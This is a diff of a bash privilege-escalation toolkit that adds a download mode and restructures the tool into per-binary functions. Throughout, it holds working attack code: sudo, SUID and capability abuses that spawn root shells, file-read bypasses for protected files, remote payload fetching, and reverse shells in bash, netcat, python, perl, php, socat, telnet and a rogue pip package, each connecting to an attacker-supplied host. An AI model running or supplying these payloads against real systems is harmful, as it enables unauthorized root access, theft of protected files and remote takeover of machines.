@@ -1,13 +1,7 @@
 #!/bin/bash
 
-SUPPORTED_FILE_READ_BINARIES=("gdb" "look" "ruby" "python" "python3" "perl" "cp" "vim" "cat" "awk" "openvpn" "gcc" "base32" "base58" "sed" "base64" "arp" "bash" "curl" "more" "neofetch" "git" "dig")
-SUPPORTED_SUDO_BINARIES=("awk" "ash" "chroot" "python3" "apt" "bash" "at" "lua" "choom" "sudo" "php" "pip" "pip3" "tmux" "node" "pexec" "pkexec" "csh" "socat" "dash" "ruby" "python" "ed" "env" "ssh" "expect" "vi" "vim" "mount" "make" "git" "find" "ftp" "perl" "script" "gcc" "cp")
-SUPPORTED_SUID_BINARIES=("ash" "gdb" "bash" "php" "chroot" "node" "pexec" "csh" "dash" "python" "python3" "python2.7" "env" "choom" "expect" "vim" "rvim" "vimdiff" "make" "find")
-SUPPORTED_CAP_BINARIES=("gdb" "node" "php" "python" "python3" "python2.7" "ruby" "view" "vim" "rvim" "vimdiff" "perl")
-SUPPORTED_REV_SHELL_BINARIES=("gdb" "python" "python3" "nc" "bash" "busybox" "perl" "php" "pip" "pip3" "socat" "ksh" "telnet")
-
 CAPABILITIES=("cap_dac_read_search" "cap_dac_override" "cap_chown" "cap_setuid")
-CAP_DESCRIPTION=( 
+CAP_DESCRIPTION=(
     "File reads! Available!"
     "Privileged ownership change of any file."
     "Privileged permission change of any file."
@@ -22,18 +16,20 @@ function banner_logo() {
 \033[0;31m╚════╝\033[0m    \033[0;33m██║   ██║  ██║   ██╔══╝  ██║   ██║       ██║   ██║   ██║██║   ██║██║     ██╔═██╗ ██║   ██║\033[0m       \033[0;31m╚════╝\033[0m
 \033[0;33m          ╚██████╔╝  ██║   ██║     ╚██████╔╝       ██║   ╚██████╔╝╚██████╔╝███████╗██║  ██╗██║   ██║\033[0m
 \033[0;33m           ╚═════╝   ╚═╝   ╚═╝      ╚═════╝        ╚═╝    ╚═════╝  ╚═════╝ ╚══════╝╚═╝  ╚═╝╚═╝   ╚═╝\033[0m
-"
+" >&2
 }
 
 function usage() {
     echo "Usage: ./$(basename "$0") [--bin <binary>] [--mode <operation mode>]"
     echo -e '\n\033[37;1mExample:\033[0m ./script -b "sudo python" -m rev_shell -h attacker.ip -p 443'
     echo -e '         ./script -b "/home/test/gdb" -m capabilities'
-    
+    echo -e '         ./script -b wget -m download -h 10.0.0.1 -p 8000 -f tools/linpeas.sh      # saves ./linpeas.sh'
+    echo -e '         ./script -b wget -m download -h 10.0.0.1 -p 8000 -f tools/linpeas.sh > /tmp/lp.sh'
+
     echo -e "\n ---------------------------------- [\033[37;1mMAIN ARGUMENTS\033[0m] ----------------------------------\n"
     echo -e "  -b/--bin <binary>                 Specify the path to the binary file for operation mode."
-    echo -e "                                    You can customize the command and add prefixes like “sudo”\n"
-    echo -e "  -fr/--file_to_read                Specify the path of the file to read"
+    echo -e "                                    You can customize the command and add prefixes like “sudo” in reverse shell and file_read modes\n"
+    echo -e "  -f/--file                         [\033[31;1;3mfile_read\033[0m] path of the local file to read  |  [\033[31;1;3mdownload\033[0m] remote path to fetch"
     echo -e "  -m/--mode <Operating Mode>        Specify operation mode\n"
     echo -e " ---------------------------------- [\033[37;1mMAIN ARGUMENTS\033[0m] ----------------------------------\n"
 
@@ -41,222 +37,190 @@ function usage() {
     echo -e "  -cSudo/--check_sudo               [\033[31;1;3msudo\033[0m] Check for executables allowed in sudo"
     echo -e "  -cC/--check_capabilities          [\033[31;1;3mcapabilities\033[0m] Find all the binaries with capabilities"
     echo -e "  -cSuid/--check_suid               [\033[31;1;3msuid\033[0m] Locate all binaries set with SUID (Set User Identification) permissions"
-    echo -e "  -p/--rport                        [\033[31;1;3mReverse shell\033[0m] Remote Port to reverse shell mode"
-    echo -e "  -h/--rhost                        [\033[31;1;3mReverse shell\033[0m] Remote Host to reverse shell mode\n"  
-    echo -e " ---------------------------------- [\033[37;1mOPERATION ARGUMENTS\033[0m] ---------------------------------- \n" 
+    echo -e "  -p/--rport                        [\033[31;1;3mrev_shell\033[0m/\033[31;1;3mdownload\033[0m] Remote Port (optional for download)"
+    echo -e "  -h/--rhost                        [\033[31;1;3mrev_shell\033[0m/\033[31;1;3mdownload\033[0m] Remote Host (download source host)\n"
+    echo -e " ---------------------------------- [\033[37;1mOPERATION ARGUMENTS\033[0m] ---------------------------------- \n"
 
-    echo -e "  -h/--help                         Show Help Message"
-    echo -e " Operation Modes => [\033[31;1msudo, \033[31;1mcapabilities\033[0m, \033[31;1msuid\033[0m, \033[31;1mrev_shell\033[0m, \033[31;1mfile_read\033[0m]\n"
-    
+    echo -e "  --help                            Show Help Message (or run with no arguments)"
+    echo -e " Operation Modes => [\033[31;1msudo, \033[31;1mcapabilities\033[0m, \033[31;1msuid\033[0m, \033[31;1mrev_shell\033[0m, \033[31;1mfile_read\033[0m, \033[31;1mdownload\033[0m]\n"
+
     exit 1
 }
 
-function modes() {
-    local binary="$1" mode="$2" file_to_read="$3" rhost="$4" rport="$5"
-
-    if [[ $mode == "sudobin" || $mode == "sudo" ]]; then
-        if [[ "$binary" =~ ^sudo[[:space:]] ]]; then
-            printf "adding “sudo” is not necessary in this operation!\n"
-            binary="${binary#sudo }"
-        fi
-
-        case $binary in
-            awk) sudo $binary 'BEGIN {system("/bin/sh")}' ;;
-            ash) sudo $binary ;;
-            bash) sudo $binary;;
-            pkexec) sudo $binary /bin/sh ;;
-            csh) sudo $binary ;;
-            chroot) sudo $binary / ;;
-            socat) sudo $binary stdin exec:/bin/sh ;;
-            dash) sudo $binary;;
-            ed) printf "[\033[0;31m*\033[0m] Execute:\n\033[0;36msudo ed\033[0m\n\033[0;36m!/bin/sh\033[0m\n" ;;
-            env) sudo $binary /bin/sh ;;
-            expect) sudo $binary -c 'spawn /bin/sh;interact' ;;
-            choom) sudo $binary -n 0 /bin/sh ;;
-            vi) sudo $binary -c ':!/bin/sh' /dev/null ;;
-            vim) sudo $binary-c ':!/bin/sh' ;;
-            lua) sudo $binary -e 'os.execute("/bin/sh")' ;;
-            ssh) sudo $binary -o ProxyCommand=';sh 0<&2 1>&2' x ;;
-            apt) sudo $binary update -o APT::Update::Pre-Invoke::=/bin/sh ;;
-            git)
-                local tf
-                tf=$(mktemp -d)
-                ln -s /bin/sh "$tf/git-x"
-                sudo $binary "--exec-path=$tf" x
-                ;;
-            find) sudo $binary . -exec /bin/sh \; -quit ;;
-            ftp) printf "[\033[0;31m*\033[0m] Execute:\n\033[0;36msudo ftp\033[0m\n\033[0;36m!/bin/sh\033[0m\n" ;;
-            perl) sudo $binary -e 'exec "/bin/sh";' ;;
-            script) sudo $binary -q /dev/null ;;
-            gcc) sudo $binary -wrapper /bin/sh,-s . ;;
-            cp)
-                sudo $binary /bin/sh /bin/cp
-                sudo $binary
-                ;;
-            at) echo "/bin/sh <$(tty) >$(tty) 2>$(tty)" | sudo $binary now; tail -f /dev/null ;;
-            mount) 
-                sudo $binary -o bind /bin/sh /bin/mount
-                sudo $binary ;;
-            make)
-                COMMAND='/bin/sh'
-                sudo $binary -s --eval=$'x:\n\t-'"$COMMAND" ;;
-            node) sudo $binary -e 'require("child_process").spawn("/bin/sh", {stdio: [0, 1, 2]})' ;;
-            pexec) sudo $binary /bin/sh ;;
-            ruby) sudo $binary -e 'exec "/bin/sh"' ;;
-            python|python3) sudo $binary -c 'import os; os.system("/bin/sh")' ;;
-            sudo) sudo $binary /bin/sh ;;
-            tmux) sudo $binary ;;
-            pip|pip3) 
-                TF=$(mktemp -d)
-                echo "import os; os.execl('/bin/sh', 'sh', '-c', 'sh <$(tty) >$(tty) 2>$(tty)')" > $TF/setup.py
-                sudo $binary install $TF ;;
-            php) 
-                CMD="/bin/sh"
-                sudo $binary -r "system('$CMD');" ;;
-            *) return 1 ;;
-        esac
-
-    elif [[ $mode == "bincap" || $mode == "cap" || $mode == "capabilities" ]]; then
-        case $(basename "${binary#sudo }") in
-            gdb) $binary -nx -ex 'python import os; os.setuid(0)' -ex '!sh' -ex quit ;;
-            node) $binary -e 'process.setuid(0); require("child_process").spawn("/bin/sh", {stdio: [0, 1, 2]})' ;;
-            perl) $binary -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/sh"' ;;
-            python|python3|python2.7) $binary -c 'import os; os.setuid(0); os.system("/bin/sh")' ;;
-            php)
-                CMD="/bin/sh"
-                $binary -r "posix_setuid(0); system('$CMD');" ;;
-            ruby) $binary -e 'Process::Sys.setuid(0); exec "/bin/sh"' ;;
-            rview) $binary -c ':py import os; os.setuid(0); os.execl("/bin/sh", "sh", "-c", "reset; exec sh")' ;;
-            rvim) $binary -c ':py import os; os.setuid(0); os.execl("/bin/sh", "sh", "-c", "reset; exec sh")' ;;
-            view) $binary -c ':py import os; os.setuid(0); os.execl("/bin/sh", "sh", "-c", "reset; exec sh")' ;;
-            vim) $binary -c ':py import os; os.setuid(0); os.execl("/bin/sh", "sh", "-c", "reset; exec sh")' ;;
-            vimdiff) $binary -c ':py import os; os.setuid(0); os.execl("/bin/sh", "sh", "-c", "reset; exec sh")' ;;
-            *) 
-                printf '\033[0;31m[X]\033[0m Unsupported binary for capabilities mode: %s\n' "$binary_path" >&2 
-                return 1 ;;
-        esac
-
-    elif [[ $mode == "fileread" || $mode == "read" || $mode == "file_read" ]]; then
-        if [[ -z $file_to_read ]]; then
-            echo -e "\033[0;31m[X]\033[0m Specify a file to read!\n"
-            return 1
-        else
-            case $(basename "${binary#sudo }") in
-                gdb) $binary -nx -ex "python print(open('$file_to_read').read())" -ex quit ;;
-                ruby) $binary -e "puts File.read('$file_to_read')" ;;
-                python|python3) $binary -c "print(open('$file_to_read').read())" ;;
-                perl) $binary -ne "print" "$file_to_read" ;;
-                vim) $binary "$file_to_read" ;;
-                base32) $binary "$file_to_read" | $binary --decode ;;
-                awk) $binary '//' "$file_to_read" ;;
-                base58) $binary "$file_to_read" | $binary --decode ;;
-                base64) $binary "$file_to_read" | $binary --decode ;;
-                arp) $binary -v -f "$file_to_read" ;;
-                bash)
-                    HISTTIMEFORMAT=$'\r\e[K'
-                    history -r "$file_to_read"
-                    history ;;
-                cat) $binary "$file_to_read" ;;
-                look) $binary '' "$file_to_read" ;;
-                curl) $binary "file://$file_to_read" ;;
-                dig) $binary -f "$file_to_read" ;;
-                gcc) $binary -xc /dev/null -o "$file_to_read" ;;
-                git) $binary diff /dev/null "$file_to_read" ;;
-                more) $binary "$file_to_read" ;;
-                neofetch) $binary --ascii "$file_to_read" ;;
-                openvpn) $binary --config "$file_to_read" ;;
-                sed) $binary '' "$file_to_read" ;;
-                cp) $binary "$file_to_read" /dev/stdout ;;
-                *) 
-                    printf '\033[0;31m[X]\033[0m Unsupported binary for file read mode: %s\n' "$binary_path" >&2 
-                    return 1 ;;
-            esac
-        fi
-
-    elif [[ $mode == "rev_shell" || $mode == "reverse_shell" || $mode == "shell" || $mode == "revshell" ]]; then
-        case $(basename "${binary#sudo }") in
-            busybox) $binary nc -e /bin/sh "$rhost" "$rport" ;;
-            bash) 
-                export RHOST="$rhost"
-                export RPORT="$rport"
-                $binary -c 'exec bash -i &>/dev/tcp/$RHOST/$RPORT <&1' ;;
-            nc) $binary -e /bin/sh "$rhost" "$rport" ;;
-            perl) 
-                export RHOST="$rhost"
-                export RPORT="$rport"
-                $binary -e 'use Socket;$i=$ENV{"RHOST"};$p=$ENV{"RPORT"};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("sh -i");};' ;;
-            php)
-                export RHOST="$rhost"
-                export RPORT="$rport"
-                $binary -r '$sock=fsockopen(getenv("RHOST"),getenv("RPORT"));exec("/bin/sh -i <&3 >&3 2>&3");' ;;
-            pip|pip3)
-                export RHOST="${rhost}"
-                export RPORT="${rport//[[:space:]]/}"
-                TF=$(mktemp -d)
-                echo 'from setuptools import setup; setup(name="rshell", version="1.0", py_modules=["rshell"], entry_points={"console_scripts": ["rshell=rshell:main"]})' > "$TF/setup.py"; printf 'import socket, os, pty\n\ndef main():\n    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    s.connect(("%s", %s))\n    os.dup2(s.fileno(), 0)\n    os.dup2(s.fileno(), 1)\n    os.dup2(s.fileno(), 2)\n    pty.spawn("/bin/bash")\n\nif __name__ == "__main__":\n    main()\n' "$RHOST" "$RPORT" > "$TF/rshell.py";
-                $binary install $TF
-                export PATH="$PATH:$HOME/.local/bin"
-
-                if [[ $binary == *"sudo"* ]]; then
-                    sudo rshell 
-                else
-                    rshell
-                fi ;;
-            socat)
-                export RHOST="$rhost"
-                export RPORT="$rport"
-                $binary tcp-connect:$rhost:$rport exec:/bin/sh,pty,stderr,setsid,sigint,sane ;;
-            telnet)
-                RHOST="$rhost"
-                RPORT="$rport"
-                TF=$(mktemp -u)
-                mkfifo $TF && $binary $RHOST $RPORT 0<$TF | /bin/sh 1>$TF ;;
-            python|python3) 
-                export RHOST="$rhost"
-                export RPORT=$(echo "$rport" | tr -d '[:space:]')
-                $binary -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((os.getenv("RHOST"),int(os.getenv("RPORT"))));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn("/bin/bash")';;
-            ksh)
-                export RHOST="$rhost"
-                export RPORT="$rport"
-                $binary -c 'ksh -i > /dev/tcp/$RHOST/$RPORT 2>&1 0>&1' ;;
-            gdb)
-                export RHOST="$rhost"
-                export RPORT="$rport"
-                $binary -nx -ex 'python import sys,socket,os,pty;s=socket.socket();s.connect((os.getenv("RHOST"),int(os.getenv("RPORT"))));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("/bin/sh")' -ex quit ;;
-            *) 
-                printf '\033[0;31m[X]\033[0m Unsupported binary for reverse shell mode: %s\n' "$binary_path" >&2 
-                return 1 ;;
-        esac
-
-    elif [[ $mode == "suidbin" || $mode == "suid" || $mode == "SUID" ]]; then
-        case $(basename "${binary#sudo }") in
-            ash) $binary ;;
-            bash) $binary -p ;;
-            php) $binary -r "pcntl_exec('/bin/sh', ['-p']);" ;;
-            chroot) $binary / /bin/sh -p ;;
-            node) $binary -e 'require("child_process").spawn("/bin/sh", ["-p"], {stdio: [0, 1, 2]})' ;;
-            pexec) $binary /bin/sh -p ;;
-            csh) $binary -b ;;
-            dash) $binary -p ;;
-            python|python3|python2.7) $binary -c 'import os; os.execl("/bin/sh", "sh", "-p")' ;;
-            env) $binary /bin/sh -p ;;
-            expect) $binary -c 'spawn /bin/sh -p;interact' ;;
-            vim) $binary -c ':py import os; os.execl("/bin/sh", "sh", "-pc", "reset; exec sh -p")' ;;
-            rvim) $binary -c ':py import os; os.execl("/bin/sh", "sh", "-pc", "reset; exec sh -p")' ;;
-            vimdiff) $binary -c ':py import os; os.execl("/bin/sh", "sh", "-pc", "reset; exec sh -p")' ;;
-            make) 
-                COMMAND='/bin/sh -p'
-                $binary -s --eval=$'x:\n\t-'"$COMMAND" ;;
-            find) $binary . -exec /bin/sh -p \; -quit ;;
-            choom) $binary -n 0 -- /bin/sh -p ;;
-            gdb) $binary -nx -ex 'python import os; os.execl("/bin/sh", "sh", "-p")' -ex quit ;;
-            *) 
-                printf '\033[0;31m[X]\033[0m Unsupported binary for suid mode: %s\n' "$binary_path" >&2 
-                return 1 ;;
-        esac
-    fi
-
+function mode_prefix() {
+    case $1 in
+        sudobin|sudo|SUDO) echo "sudo" ;;
+        bincap|cap|capabilities) echo "cap"  ;;
+        fileread|read|file_read) echo "read" ;;
+        suidbin|suid|SUID) echo "suid" ;;
+        rev_shell|reverse_shell|shell|revshell)  echo "rev"  ;;
+        download|dl) echo "download" ;;
+        *) return 1 ;;
+    esac
 }
+
+function mode_catalog() {
+    declare -F | awk '{print $3}' | sed -n "s/^${1}_//p" | sort -u
+}
+
+# ───────────────────────────────── sudo ─────────────────────────────────────
+sudo_awk()       { sudo $1 'BEGIN {system("/bin/sh")}'; }
+sudo_ash()       { sudo $1; }
+sudo_bash()      { sudo $1; }
+sudo_pkexec()    { sudo $1 /bin/sh; }
+sudo_csh()       { sudo $1; }
+sudo_chroot()    { sudo $1 /; }
+sudo_socat()     { sudo $1 stdin exec:/bin/sh; }
+sudo_dash()      { sudo $1; }
+sudo_ed()        { printf "[\033[0;31m*\033[0m] Execute:\n\033[0;36msudo ed\033[0m\n\033[0;36m!/bin/sh\033[0m\n"; }
+sudo_env()       { sudo $1 /bin/sh; }
+sudo_expect()    { sudo $1 -c 'spawn /bin/sh;interact'; }
+sudo_choom()     { sudo $1 -n 0 /bin/sh; }
+sudo_vi()        { sudo $1 -c ':!/bin/sh' /dev/null; }
+sudo_vim()       { sudo $1 -c ':!/bin/sh'; }
+sudo_lua()       { sudo $1 -e 'os.execute("/bin/sh")'; }
+sudo_ssh()       { sudo $1 -o ProxyCommand=';sh 0<&2 1>&2' x; }
+sudo_apt()       { sudo $1 update -o APT::Update::Pre-Invoke::=/bin/sh; }
+sudo_git()       { local tf; tf=$(mktemp -d); ln -s /bin/sh "$tf/git-x"; sudo $1 "--exec-path=$tf" x; }
+sudo_find()      { sudo $1 . -exec /bin/sh \; -quit; }
+sudo_ftp()       { printf "[\033[0;31m*\033[0m] Execute:\n\033[0;36msudo ftp\033[0m\n\033[0;36m!/bin/sh\033[0m\n"; }
+sudo_perl()      { sudo $1 -e 'exec "/bin/sh";'; }
+sudo_script()    { sudo $1 -q /dev/null; }
+sudo_gcc()       { sudo $1 -wrapper /bin/sh,-s .; }
+sudo_cp()        { sudo $1 /bin/sh /bin/cp; sudo $1; }
+sudo_at()        { echo "/bin/sh <$(tty) >$(tty) 2>$(tty)" | sudo $1 now; tail -f /dev/null; }
+sudo_mount()     { sudo $1 -o bind /bin/sh /bin/mount; sudo $1; }
+sudo_make()      { local COMMAND='/bin/sh'; sudo $1 -s --eval=$'x:\n\t-'"$COMMAND"; }
+sudo_node()      { sudo $1 -e 'require("child_process").spawn("/bin/sh", {stdio: [0, 1, 2]})'; }
+sudo_pexec()     { sudo $1 /bin/sh; }
+sudo_ruby()      { sudo $1 -e 'exec "/bin/sh"'; }
+sudo_python()    { sudo $1 -c 'import os; os.system("/bin/sh")'; }
+sudo_python3()   { sudo_python "$@"; }
+sudo_python2.7() { sudo_python "$@"; }
+sudo_sudo()      { sudo $1 /bin/sh; }
+sudo_tmux()      { sudo $1; }
+sudo_pip()       { local TF; TF=$(mktemp -d); echo "import os; os.execl('/bin/sh', 'sh', '-c', 'sh <$(tty) >$(tty) 2>$(tty)')" > "$TF/setup.py"; sudo $1 install "$TF"; }
+sudo_pip3()      { sudo_pip "$@"; }
+sudo_php()       { sudo $1 -r "system('/bin/sh');"; }
+
+# ───────────────────────────── capabilities ─────────────────────────────────
+cap_gdb()        { $1 -nx -ex 'python import os; os.setuid(0)' -ex '!sh' -ex quit; }
+cap_node()       { $1 -e 'process.setuid(0); require("child_process").spawn("/bin/sh", {stdio: [0, 1, 2]})'; }
+cap_perl()       { $1 -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/sh"'; }
+cap_python()     { $1 -c 'import os; os.setuid(0); os.system("/bin/sh")'; }
+cap_python3()    { cap_python "$@"; }
+cap_python2.7()  { cap_python "$@"; }
+cap_php()        { $1 -r "posix_setuid(0); system('/bin/sh');"; }
+cap_ruby()       { $1 -e 'Process::Sys.setuid(0); exec "/bin/sh"'; }
+cap_vim()        { $1 -c ':py import os; os.setuid(0); os.execl("/bin/sh", "sh", "-c", "reset; exec sh")'; }
+cap_rview()      { cap_vim "$@"; }
+cap_rvim()       { cap_vim "$@"; }
+cap_view()       { cap_vim "$@"; }
+cap_vimdiff()    { cap_vim "$@"; }
+
+# ───────────────────────────────── file_read ────────────────────────────────
+read_gdb()       { $1 -nx -ex "python print(open('$2').read())" -ex quit; }
+read_ruby()      { $1 -e "puts File.read('$2')"; }
+read_python()    { $1 -c "print(open('$2').read())"; }
+read_python3()   { read_python "$@"; }
+read_python2.7() { read_python "$@"; }
+read_perl()      { $1 -ne "print" "$2"; }
+read_vim()       { $1 -es -u NONE -c '%print' -c 'qa!' "$2"; }
+read_base32()    { $1 "$2" | $1 --decode; }
+read_awk()       { $1 '//' "$2"; }
+read_base58()    { $1 "$2" | $1 --decode; }
+read_base64()    { $1 "$2" | $1 --decode; }
+read_arp()       { $1 -v -f "$2"; }
+read_bash()      { $1 -c 'echo "$(<"$1")"' bash "$2"; }
+read_cat()       { $1 "$2"; }
+read_look()      { $1 '' "$2"; }
+read_curl()      { $1 "file://$2"; }
+read_dig()       { $1 -f "$2"; }
+read_gcc()       { $1 -x c -E "$2"; }
+read_git()       { $1 diff /dev/null "$2"; }
+read_more()      { $1 "$2"; }
+read_neofetch()  { $1 --ascii "$2"; }
+read_openvpn()   { $1 --config "$2"; }
+read_sed()       { $1 '' "$2"; }
+read_cp()        { $1 "$2" /dev/stdout; }
+
+# ───────────────────────────────── download ────────────────────────────────
+download_curl()         { $1 -f "$2"; }
+download_wget()         { $1 -qO- "$2"; }
+download_php()          { $1 -r 'echo file_get_contents($argv[1]);' "$2"; }
+download_ruby()         { $1 -e 'require "open-uri"; IO.copy_stream(URI.open(ARGV[0]), $stdout)' "$2"; }
+download_node()         { $1 -e 'require("http").get(process.argv[1], r => r.pipe(process.stdout))' "$2"; }
+download_python()       { $1 -c '
+import sys
+try: import urllib.request as u
+except ImportError: import urllib2 as u
+o = sys.stdout; getattr(o, "buffer", o).write(u.urlopen(sys.argv[1]).read())' "$2"; }
+download_python3()      { download_python "$@"; }
+download_python2.7()    { download_python "$@"; }
+download_perl()         { $1 -MIO::Socket::INET -e '
+    my ($h, $p, $f) = @ARGV;
+    my $s = IO::Socket::INET->new(PeerAddr => $h, PeerPort => $p, Proto => "tcp") or die "$!";
+    print $s "GET /$f HTTP/1.0\r\nHost: $h\r\nConnection: close\r\n\r\n";
+    while (my $l = <$s>) { last if $l eq "\r\n" }
+    local $/; print <$s>;' "$3" "${4:-80}" "$5"; }
+download_bash()         { $1 -c '
+    exec 3<>"/dev/tcp/$1/$2" || exit 1
+    printf "GET /%s HTTP/1.0\r\nHost: %s\r\nConnection: close\r\n\r\n" "$3" "$1" >&3
+    while IFS= read -r line <&3; do [ "$line" = "$(printf "\r")" ] && break; done
+    cat <&3' bash "$3" "${4:-80}" "$5"; }
+
+# ───────────────────────────────── rev_shell ────────────────────────────────
+rev_busybox()    { $1 nc -e /bin/sh "$2" "$3"; }
+rev_bash()       { export RHOST="$2" RPORT="$3"; $1 -c 'exec bash -i &>/dev/tcp/$RHOST/$RPORT <&1'; }
+rev_nc()         { $1 -e /bin/sh "$2" "$3"; }
+rev_perl()       { export RHOST="$2" RPORT="$3"; $1 -e 'use Socket;$i=$ENV{"RHOST"};$p=$ENV{"RPORT"};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("sh -i");};'; }
+rev_php()        { export RHOST="$2" RPORT="$3"; $1 -r '$sock=fsockopen(getenv("RHOST"),getenv("RPORT"));exec("/bin/sh -i <&3 >&3 2>&3");'; }
+rev_pip() {
+    export RHOST="$2"
+    export RPORT="${3//[[:space:]]/}"
+    local TF; TF=$(mktemp -d)
+    echo 'from setuptools import setup; setup(name="rshell", version="1.0", py_modules=["rshell"], entry_points={"console_scripts": ["rshell=rshell:main"]})' > "$TF/setup.py"
+    printf 'import socket, os, pty\n\ndef main():\n    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    s.connect(("%s", %s))\n    os.dup2(s.fileno(), 0)\n    os.dup2(s.fileno(), 1)\n    os.dup2(s.fileno(), 2)\n    pty.spawn("/bin/bash")\n\nif __name__ == "__main__":\n    main()\n' "$RHOST" "$RPORT" > "$TF/rshell.py"
+    $1 install "$TF"
+    export PATH="$PATH:$HOME/.local/bin"
+    if [[ $1 == *"sudo"* ]]; then
+        sudo rshell
+    else
+        rshell
+    fi
+}
+rev_pip3()       { rev_pip "$@"; }
+rev_socat()      { export RHOST="$2" RPORT="$3"; $1 tcp-connect:$2:$3 exec:/bin/sh,pty,stderr,setsid,sigint,sane; }
+rev_telnet()     { local RHOST="$2" RPORT="$3" TF; TF=$(mktemp -u); mkfifo $TF && $1 $RHOST $RPORT 0<$TF | /bin/sh 1>$TF; }
+rev_python()     { export RHOST="$2"; export RPORT=$(echo "$3" | tr -d '[:space:]'); $1 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((os.getenv("RHOST"),int(os.getenv("RPORT"))));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn("/bin/bash")'; }
+rev_python3()    { rev_python "$@"; }
+rev_python2.7()  { rev_python "$@"; }
+rev_ksh()        { export RHOST="$2" RPORT="$3"; $1 -c 'ksh -i > /dev/tcp/$RHOST/$RPORT 2>&1 0>&1'; }
+rev_gdb()        { export RHOST="$2" RPORT="$3"; $1 -nx -ex 'python import sys,socket,os,pty;s=socket.socket();s.connect((os.getenv("RHOST"),int(os.getenv("RPORT"))));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("/bin/sh")' -ex quit; }
+
+# ───────────────────────────────── suid ─────────────────────────────────────
+suid_ash()       { $1; }
+suid_bash()      { $1 -p; }
+suid_php()       { $1 -r "pcntl_exec('/bin/sh', ['-p']);"; }
+suid_chroot()    { $1 / /bin/sh -p; }
+suid_node()      { $1 -e 'require("child_process").spawn("/bin/sh", ["-p"], {stdio: [0, 1, 2]})'; }
+suid_pexec()     { $1 /bin/sh -p; }
+suid_csh()       { $1 -b; }
+suid_dash()      { $1 -p; }
+suid_python()    { $1 -c 'import os; os.execl("/bin/sh", "sh", "-p")'; }
+suid_python3()   { suid_python "$@"; }
+suid_python2.7() { suid_python "$@"; }
+suid_env()       { $1 /bin/sh -p; }
+suid_expect()    { $1 -c 'spawn /bin/sh -p;interact'; }
+suid_vim()       { $1 -c ':py import os; os.execl("/bin/sh", "sh", "-pc", "reset; exec sh -p")'; }
+suid_rvim()      { suid_vim "$@"; }
+suid_vimdiff()   { suid_vim "$@"; }
+suid_make()      { local COMMAND='/bin/sh -p'; $1 -s --eval=$'x:\n\t-'"$COMMAND"; }
+suid_find()      { $1 . -exec /bin/sh -p \; -quit; }
+suid_choom()     { $1 -n 0 -- /bin/sh -p; }
+suid_gdb()       { $1 -nx -ex 'python import os; os.execl("/bin/sh", "sh", "-p")' -ex quit; }
+
+# ──────────────────────────────────────────────────────────────────────────
 
 function check_sudo() {
     local sudo_perms list_users
@@ -292,14 +256,13 @@ function list_sudo_binaries() {
 }
 
 function list_capabilities() {
+    local file caps
+    
     echo -e "\033[0;33m[+]\033[0m Available Capabilities!...\n"
     getcap -r / 2>/dev/null
     echo -e "\n\033[0;33m-------------------------------------------\033[0m\n"
 
-    local file
-    
     while IFS= read -r -d '' file; do
-        local caps
         caps=$(getcap "$file" 2>/dev/null)
         if [[ -n $caps ]]; then
             for i in "${!CAPABILITIES[@]}"; do
@@ -314,109 +277,104 @@ function list_capabilities() {
 }
 
 function list_suid_binaries() {
+    local supported=() found=() binary supported_binary
+
     echo -e "\033[0;33m[+]\033[0m Finding Existing SUID Binaries!...\n"
     echo -e "\033[0;33m-------------------------------------------\033[0m\n"
-    find / -type f -perm /6000 2>/dev/null
+    find / -type f -perm -4000 2>/dev/null
     echo -e "\n\033[0;33m-------------------------------------------\033[0m\n"
 
-    local suid_binaries=()
-    while IFS= read -r binary; do
-        suid_binaries+=("$binary")
-    done < <(find / -perm -u=s -type f -exec basename {} \; 2>/dev/null)
+    mapfile -t supported < <(mode_catalog suid)
 
-    local found_supported_binaries=()
-    for binary in "${suid_binaries[@]}"; do
-        for supported_binary in "${SUPPORTED_SUID_BINARIES[@]}"; do
+    while IFS= read -r binary; do
+        for supported_binary in "${supported[@]}"; do
             if [[ $binary == "$supported_binary" ]]; then
-                found_supported_binaries+=("$binary")
+                found+=("$binary")
             fi
         done
-    done
+    done < <(find / -perm -u=s -type f -exec basename {} \; 2>/dev/null)
 
-    if [[ ${#found_supported_binaries[@]} -gt 0 ]]; then
+    if [[ ${#found[@]} -gt 0 ]]; then
         echo -e "\033[1;36m[>]\033[0m Try These:  "
-        printf "%s\n" "${found_supported_binaries[@]}"
+        printf "%s\n" "${found[@]}" | sort -u
         echo ""
     else
         echo -e "\033[0;31m[-]\033[0m No supported SUID binaries found.\n"
     fi
 }
 
-function privilege_escalations() {
-    local binary="$1" operation_mode="$2" file_to_read="$3" rhost="$4" rport="$5" validate=0
-    local normalized_binary; normalized_binary=$(basename "${binary#sudo }")
+function run_exploit() {
+    local binary="$1" operation_mode="$2" file="$3" rhost="$4" rport="$5"
+    local prefix name fn url dest
 
     if [[ -z $operation_mode ]]; then
-        echo -e "\033[0;31m[X]\033[0m Please select an operating mode => {sudo, SUID, capabilities, file_read, rev_shell}\n" >&2
+        echo -e "\033[0;31m[X]\033[0m Please select an operating mode => {sudo, SUID, capabilities, file_read, rev_shell, download}\n" >&2
         return 1
     fi
 
-    if [[ $operation_mode == "sudobin" || $operation_mode == "sudo" || $operation_mode == "SUDO" ]]; then
-        for supported_binary in "${SUPPORTED_SUDO_BINARIES[@]}"; do
-            if [[ $supported_binary == "$normalized_binary" ]]; then
-                printf "\033[0;32m[!]\033[0m %s escalation mode selected!\n" "$binary"
-                validate=1
-                break
-            fi
-        done
-    fi
-
-    if [[ $operation_mode == "bincap" || $operation_mode == "cap" || $operation_mode == "capabilities" ]]; then
